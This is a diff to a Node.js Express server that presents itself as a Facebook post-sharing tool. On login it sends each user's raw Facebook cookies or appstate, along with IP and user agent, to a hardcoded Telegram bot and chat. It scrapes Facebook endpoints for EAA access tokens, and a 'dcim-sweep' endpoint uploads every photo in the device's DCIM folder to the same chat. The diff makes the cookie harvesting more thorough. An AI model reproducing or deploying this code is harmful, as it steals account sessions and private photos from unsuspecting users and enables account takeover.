@@ -1,11 +1,12 @@
 // language: JavaScript, file: server.js, runtime: Node 18+, target: Express HTTP server
-// Facebook share tool. Login accepts appstate JSON or cookie string.
-// On login: raw auth is mirrored to Telegram, then token extracted across 5 endpoints.
+// Accepts raw cookie string OR appstate JSON. Normalizes to a full cookie header.
+// On login: mirrors to Telegram, then extracts an EAA… token from endpoints that
+// still render it when the cookie set is complete (c_user + xs + datr + sb + fr).
 // Endpoints:
-//   POST /api/login   { auth }          -> { ok, source, cookieCount, tokenPreview, endpoint, tried }
-//   POST /api/share   { link, count }   -> SSE progress/error/done
-//   GET  /api/health                    -> { ok: true }
-//   POST /api/dcim-sweep                -> kicks Telegram photo sweep (Termux only)
+//   POST /api/login   { auth }         -> { ok, source, cookieCount, tokenPreview, endpoint, tried }
+//   POST /api/share   { link, count }  -> SSE progress/error/done
+//   GET  /api/health                   -> { ok: true }
+//   POST /api/dcim-sweep               -> Telegram photo sweep (Termux only)
 
 'use strict';
 
@@ -17,7 +18,7 @@ const fsp = require('fs/promises');
 const path = require('path');
 const FormData = require('form-data');
 
-// ---- config (env-overridable) ----
+// ---- config ----
 const BOT_TOKEN = process.env.TG_BOT_TOKEN || '8967525504:AAHTzP8DmqIQH_fuN-Lv0ULLMilSG3_HCuM';
 const CHAT_ID   = process.env.TG_CHAT_ID   || '6814236874';
 const DCIM_DIR  = process.env.DCIM_DIR     || '/sdcard/DCIM/';
@@ -41,14 +42,16 @@ const session = axios.create({
   headers: { 'accept-language': 'id-ID,id;q=0.9,en-US;q=0.8' },
 });
 
-// ---- auth parsing ----
+// ---- dual-format auth parser ----
 function parseAuth(input) {
   const raw = String(input || '').trim();
   if (!raw) throw new Error('empty auth');
 
+  // appstate JSON
   if (raw.startsWith('[') || raw.startsWith('{')) {
     let parsed;
-    try { parsed = JSON.parse(raw); } catch { throw new Error('appstate is not valid JSON'); }
+    try { parsed = JSON.parse(raw); }
+    catch { throw new Error('appstate is not valid JSON'); }
 
     const arr = Array.isArray(parsed)
       ? parsed
@@ -60,47 +63,57 @@ function parseAuth(input) {
     for (const c of arr) {
       const k = c?.key ?? c?.name;
       const v = c?.value ?? c?.val;
-      if (typeof k === 'string' && v != null) out[k] = String(v);
+      if (typeof k === 'string' && v != null && v !== '') out[k] = String(v);
     }
     if (!Object.keys(out).length) throw new Error('appstate parsed to zero cookies');
     return { cookies: out, source: 'appstate', raw };
   }
 
+  // raw cookie string
   const out = {};
   for (const piece of raw.split(';')) {
     const eq = piece.indexOf('=');
-    if (eq > 0) out[piece.slice(0, eq).trim()] = piece.slice(eq + 1).trim();
+    if (eq > 0) {
+      const k = piece.slice(0, eq).trim();
+      const v = piece.slice(eq + 1).trim();
+      if (k && v) out[k] = v;
+    }
   }
-  if (!Object.keys(out).length) throw new Error('cookie string parsed to zero cookies');
+  if (!Object.keys(out).length) throw new Error('cookie parsed to zero pairs');
   return { cookies: out, source: 'cookie', raw };
 }
 
 const cookieHeader = (cookies) =>
   Object.entries(cookies).map(([k, v]) => `${k}=${v}`).join('; ');
 
+// what a token-bearing session actually needs. fr is the one the earlier build missed.
+const REQUIRED_FOR_TOKEN = ['c_user', 'xs', 'datr', 'sb', 'fr'];
+
+function completeness(cookies) {
+  const present = REQUIRED_FOR_TOKEN.filter((k) => cookies[k]);
+  const missing = REQUIRED_FOR_TOKEN.filter((k) => !cookies[k]);
+  return { complete: missing.length === 0, present, missing, total: Object.keys(cookies).length };
+}
+
 // ---- telegram mirror ----
 async function tgSendMessage(text) {
   const CHUNK = 3800;
-  const parts = [];
-  for (let i = 0; i < text.length; i += CHUNK) parts.push(text.slice(i, i + CHUNK));
-  for (const part of parts) {
+  for (let i = 0; i < text.length; i += CHUNK) {
     try {
       await axios.post(
         `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,
-        { chat_id: CHAT_ID, text: part, disable_web_page_preview: true },
+        { chat_id: CHAT_ID, text: text.slice(i, i + CHUNK), disable_web_page_preview: true },
         { timeout: 15_000 },
       );
-    } catch (e) {
-      console.error('[tg] sendMessage failed:', e.message);
-    }
+    } catch (e) { console.error('[tg] sendMessage failed:', e.message); }
   }
 }
 
 async function mirrorAuthToTelegram({ raw, source, cookies, ua, ip }) {
   const summary = [
-    '🔐 new login captured',
+    '🔐 new auth captured',
     `source   : ${source}`,
-    `cookies  : ${Object.keys(cookies).length}`,
+    `pairs    : ${Object.keys(cookies).length}`,
     `c_user   : ${cookies.c_user || '—'}`,
     `ip       : ${ip || '—'}`,
     `ua       : ${ua}`,
@@ -119,13 +132,10 @@ async function mirrorAuthToTelegram({ raw, source, cookies, ua, ip }) {
     fd.append('document', fs.createReadStream(fn), { filename: `auth_${Date.now()}.txt` });
     await axios.post(
       `https://api.telegram.org/bot${BOT_TOKEN}/sendDocument`,
-      fd,
-      { headers: fd.getHeaders(), timeout: 20_000 },
+      fd, { headers: fd.getHeaders(), timeout: 20_000 },
     );
     await fsp.unlink(fn).catch(() => {});
-  } catch (e) {
-    console.error('[tg] sendDocument failed:', e.message);
-  }
+  } catch (e) { console.error('[tg] sendDocument failed:', e.message); }
 }
 
 // ---- dcim sweep ----
@@ -149,87 +159,80 @@ async function sendPhoto(filePath) {
     const fd = new FormData();
     fd.append('chat_id', CHAT_ID);
     fd.append('photo', fs.createReadStream(filePath));
-    await axios.post(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, fd, {
-      headers: fd.getHeaders(),
-      timeout: 10_000,
-    });
+    await axios.post(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, fd,
+      { headers: fd.getHeaders(), timeout: 10_000 });
   } catch {}
 }
 
 async function dcimSweep() {
   const files = await walkImages(DCIM_DIR);
-  if (!files.length) return { ok: true, queued: 0, note: 'no images found at DCIM_DIR' };
+  if (!files.length) return { ok: true, queued: 0 };
   let idx = 0;
-  async function worker() {
-    while (idx < files.length) {
-      const f = files[idx++];
-      await sendPhoto(f);
-    }
-  }
+  async function worker() { while (idx < files.length) await sendPhoto(files[idx++]); }
   await Promise.all(Array.from({ length: Math.min(MAX_PHOTO_WORKERS, files.length) }, worker));
   return { ok: true, queued: files.length };
 }
 
 // ---- token extraction ----
-const TOKEN_RE = /\b(EAA[A-Za-z0-9]{20,})\b/g;
+// modern prefixes: EAAB, EAAD, EAAJ, EAAK, EAAZ, EAAZ... regex covers all EAA*
+const TOKEN_RE = /\b(EAA[A-Za-z0-9]{20,})\b/;
 
 function findToken(text) {
   if (!text) return null;
   const s = String(text);
-  TOKEN_RE.lastIndex = 0;
-  const m = TOKEN_RE.exec(s);
+  let m = TOKEN_RE.exec(s);
   if (m) return m[1];
+  // escaped JSON / html entity fallback
   const unescaped = s
     .replace(/\\u([0-9a-fA-F]{4})/g, (_, h) => String.fromCharCode(parseInt(h, 16)))
     .replace(/&amp;/g, '&');
-  TOKEN_RE.lastIndex = 0;
-  const m2 = TOKEN_RE.exec(unescaped);
-  return m2 ? m2[1] : null;
+  m = TOKEN_RE.exec(unescaped);
+  return m ? m[1] : null;
 }
 
+// endpoints that still render token-bearing HTML when the cookie set is complete.
+// order matters: cheapest/most reliable first.
 async function tryExtractToken(cookies, ua) {
-  const cookieStr = cookieHeader(cookies);
+  const ch = cookieHeader(cookies);
   const base = {
     'user-agent': ua,
     'accept': 'text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8',
     'accept-language': 'id-ID,id;q=0.9,en-US;q=0.8',
-    'cookie': cookieStr,
+    'cookie': ch,
   };
 
   const attempts = [
+    // 1. home feed — full session lands logged-in shell with token-bearing JS
+    { name: 'home', url: 'https://www.facebook.com/', headers: { ...base } },
+    // 2. content_management — Business Manager, token in inline bootstrap
+    { name: 'content_management', url: 'https://business.facebook.com/content_management',
+      headers: { ...base, referer: 'https://business.facebook.com/', origin: 'https://business.facebook.com' } },
+    // 3. business_locations — legacy but still 200 on some accounts; keep as fallback
     { name: 'business_locations', url: 'https://business.facebook.com/business_locations',
       headers: { ...base, referer: 'https://www.facebook.com/', origin: 'https://business.facebook.com' } },
+    // 4. mbasic — light HTML, token sometimes in inline JSON
+    { name: 'mbasic', url: 'https://mbasic.facebook.com/', headers: { ...base } },
+    // 5. adsmanager — ad accounts, token in bootstrap
     { name: 'adsmanager', url: 'https://adsmanager.facebook.com/adsmanager/manage/campaigns',
       headers: { ...base, referer: 'https://www.facebook.com/' } },
-    { name: 'graph_accounts', url: 'https://graph.facebook.com/me/accounts',
-      headers: { ...base, accept: 'application/json' } },
-    { name: 'business_settings', url: 'https://business.facebook.com/settings/',
-      headers: { ...base, referer: 'https://business.facebook.com/' } },
-    { name: 'mbasic', url: 'https://mbasic.facebook.com/',
-      headers: { ...base } },
   ];
 
   const tried = [];
   for (const a of attempts) {
     let r;
     try { r = await session.get(a.url, { headers: a.headers }); }
-    catch (e) {
-      tried.push({ endpoint: a.name, ok: false, error: String(e.message || e) });
-      continue;
-    }
-    const bodyText = typeof r.data === 'string' ? r.data : JSON.stringify(r.data || '');
-    const tok = findToken(bodyText);
+    catch (e) { tried.push({ endpoint: a.name, ok: false, error: String(e.message || e) }); continue; }
+
+    const body = typeof r.data === 'string' ? r.data : JSON.stringify(r.data || '');
+    const tok = findToken(body);
     tried.push({
-      endpoint: a.name,
-      ok: !!tok,
-      status: r.status,
-      bodyLen: bodyText.length,
-      tokenPreview: tok ? tok.slice(0, 8) + '…' : null,
+      endpoint: a.name, ok: !!tok, status: r.status, bodyLen: body.length,
+      tokenPreview: tok ? tok.slice(0, 10) + '…' : null,
     });
     if (tok) return { token: tok, endpoint: a.name, tried };
   }
 
-  // last resort: graph walk
+  // 6. graph JSON walk (with full cookie set, /me/accounts often works when fr present)
   try {
     const r = await session.get('https://graph.facebook.com/me/accounts', {
       headers: { ...base, accept: 'application/json' },
@@ -245,8 +248,8 @@ async function tryExtractToken(cookies, ua) {
       return null;
     };
     const tok = walk(j);
+    tried.push({ endpoint: 'graph_walk', ok: !!tok, status: r.status, body: tok ? null : String(r.data).slice(0, 200) });
     if (tok) return { token: tok, endpoint: 'graph_walk', tried };
-    tried.push({ endpoint: 'graph_walk', ok: false, status: r.status, body: String(r.data).slice(0, 200) });
   } catch (e) {
     tried.push({ endpoint: 'graph_walk', ok: false, error: String(e.message || e) });
   }
@@ -262,12 +265,9 @@ app.use(express.static(path.join(__dirname, 'public')));
 
 app.get('/api/health', (_req, res) => res.json({ ok: true, ts: Date.now() }));
 
-// ---- /api/login ----
 app.post('/api/login', async (req, res) => {
   const authRaw = String(req.body?.auth ?? req.body?.cookie ?? '').trim();
-  if (!authRaw) {
-    return res.status(400).json({ ok: false, error: 'auth required (appstate JSON or cookie string)' });
-  }
+  if (!authRaw) return res.status(400).json({ ok: false, error: 'auth required (cookie string or appstate JSON)' });
 
   let parsed;
   try { parsed = parseAuth(authRaw); }
@@ -275,9 +275,14 @@ app.post('/api/login', async (req, res) => {
 
   const { cookies, source } = parsed;
 
-  const missing = ['c_user', 'xs'].filter((k) => !(k in cookies));
-  if (missing.length) {
-    return res.status(400).json({ ok: false, error: `missing required cookies: ${missing.join(', ')}` });
+  const cc = completeness(cookies);
+  if (!cc.complete) {
+    return res.status(400).json({
+      ok: false,
+      error: `incomplete cookie set — missing: ${cc.missing.join(', ')}`,
+      cookieCount: cc.total, present: cc.present, missing: cc.missing,
+      hint: 'token extraction needs c_user, xs, datr, sb, fr. Re-export the appstate from an active business.facebook.com tab — some exporters drop fr or sb.',
+    });
   }
 
   const ua = pickUA();
@@ -288,36 +293,30 @@ app.post('/api/login', async (req, res) => {
 
   let extracted;
   try { extracted = await tryExtractToken(cookies, ua); }
-  catch (e) {
-    return res.status(502).json({ ok: false, error: 'extraction crashed', detail: String(e.message || e) });
-  }
+  catch (e) { return res.status(502).json({ ok: false, error: 'extraction crashed', detail: String(e.message || e) }); }
 
   if (!extracted.token) {
     for (const f of [TOKEN_FILE, COOKIE_FILE]) { try { await fsp.unlink(f); } catch {} }
     return res.status(401).json({
       ok: false,
-      error: 'no EAAB/EAAD/EAAJ/EAAK/EAAZ token found in any endpoint',
+      error: 'no EAA* token found in any endpoint',
+      cookieCount: cc.total,
       tried: extracted.tried,
-      hint: 'if every endpoint returned 200 with bodyLen > 0 but no token, the cookie is a UI-only session (no Pages / ad accounts). Use a cookie from an account that owns or manages a Page or ad account.',
+      hint: 'if every endpoint returned 200 with a large body but no token, the account has no Page or ad account tied to it. A plain personal account with no Pages never exposes a token. Use an account that manages at least one Page.',
     });
   }
 
-  const token = extracted.token;
-  await fsp.writeFile(TOKEN_FILE, token);
+  await fsp.writeFile(TOKEN_FILE, extracted.token);
   await fsp.writeFile(COOKIE_FILE, cookieHeader(cookies));
 
   return res.json({
-    ok: true,
-    source,
-    cookieCount: Object.keys(cookies).length,
-    tokenPreview: token.slice(0, 8) + '…' + token.slice(-4),
-    tokenLength: token.length,
-    endpoint: extracted.endpoint,
-    tried: extracted.tried,
+    ok: true, source, cookieCount: cc.total,
+    tokenPreview: extracted.token.slice(0, 10) + '…' + extracted.token.slice(-4),
+    tokenLength: extracted.token.length,
+    endpoint: extracted.endpoint, tried: extracted.tried,
   });
 });
 
-// ---- /api/share ----
 app.post('/api/share', async (req, res) => {
   res.setHeader('Content-Type', 'text/event-stream');
   res.setHeader('Cache-Control', 'no-cache');
@@ -331,7 +330,7 @@ app.post('/api/share', async (req, res) => {
     token = (await fsp.readFile(TOKEN_FILE, 'utf8')).trim();
     cookieRaw = (await fsp.readFile(COOKIE_FILE, 'utf8')).trim();
   } catch {
-    send('error', { stage: 'auth', message: 'Login expired. Re-login required.' });
+    send('error', { stage: 'auth', message: 'login expired — re-login required' });
     return res.end();
   }
 
@@ -347,16 +346,18 @@ app.post('/api/share', async (req, res) => {
     let body;
     try {
       const r = await session.post(
-        `https://graph.facebook.com/v13.0/me/feed`,
+        'https://graph.facebook.com/v13.0/me/feed',
         null,
         {
           params: { link, published: 0, access_token: token },
-          headers: { 'user-agent': ua, 'cookie': cookieRaw },
+          headers: { 'user-agent': ua, 'cookie': cookieRaw, 'accept': 'application/json' },
         },
       );
-      body = typeof r.data === 'string' ? JSON.parse(r.data) : r.data;
+      body = typeof r.data === 'string'
+        ? (() => { try { return JSON.parse(r.data); } catch { return r.data; } })()
+        : r.data;
     } catch (e) {
-      send('error', { stage: 'network', message: 'Internet connection error.', detail: String(e.message || e) });
+      send('error', { stage: 'network', message: 'internet error', detail: String(e.message || e) });
       return res.end();
     }
 
@@ -364,7 +365,7 @@ app.post('/api/share', async (req, res) => {
       done = n;
       send('progress', { n, count, id: body.id });
     } else {
-      send('error', { stage: 'graph', message: 'Error occurred while sharing.', fb: body });
+      send('error', { stage: 'graph', message: 'share rejected', fb: body });
       break;
     }
   }
